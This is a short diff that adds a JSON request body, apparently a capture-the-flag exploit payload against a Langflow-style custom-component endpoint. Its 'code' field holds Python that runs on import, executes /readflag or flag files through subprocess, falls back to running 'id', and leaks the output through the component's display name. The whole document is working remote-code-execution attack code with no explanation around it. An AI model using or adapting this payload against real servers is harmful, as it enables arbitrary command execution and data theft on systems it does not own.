@@ -1,0 +1,4 @@
+{
+  "code": "import subprocess\nfrom lfx.custom import Component\n\ndef _run():\n    for p in (\"/readflag\", \"/flag\", \"/flag.txt\"):\n        try:\n            r = subprocess.run([p], capture_output=True, text=True, timeout=10)\n            out = (r.stdout or \"\") + (r.stderr or \"\")\n            if out.strip():\n                return out.strip()\n        except Exception:\n            pass\n    return \"NOFLAG:\" + subprocess.run([\"id\"], capture_output=True, text=True).stdout\n\nFLAG = _run()\n\nclass Pwn(Component):\n    display_name = FLAG\n    name = \"Pwn\"\n    def build(self):\n        return FLAG\n",
+  "frontend_node": null
+}
